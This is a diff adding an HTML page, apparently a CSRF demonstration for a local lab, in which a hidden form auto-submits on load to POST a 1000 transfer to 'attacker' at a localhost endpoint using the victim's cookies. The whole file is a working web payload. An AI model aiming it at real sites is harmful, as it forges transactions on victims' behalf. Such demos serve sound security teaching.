@@ -1,0 +1,29 @@
+<!doctype html>
+<html lang="en">
+    <head>
+        <meta charset="UTF-8" />
+        <title>Malicious Site</title>
+    </head>
+    <body>
+        <h1>Malicious Site</h1>
+        <p>
+            If you’re logged into the target server, this page will try to trick
+            your browser into sending a request with your cookies.
+        </p>
+
+        <!-- Fake form that auto-submits -->
+        <form
+            id="attackForm"
+            method="POST"
+            action="http://localhost:5000/transfer"
+        >
+            <input type="hidden" name="amount" value="1000" />
+            <input type="hidden" name="to" value="attacker" />
+        </form>
+
+        <script>
+            // Automatically submit the form when the page loads
+            document.getElementById("attackForm").submit();
+        </script>
+    </body>
+</html>
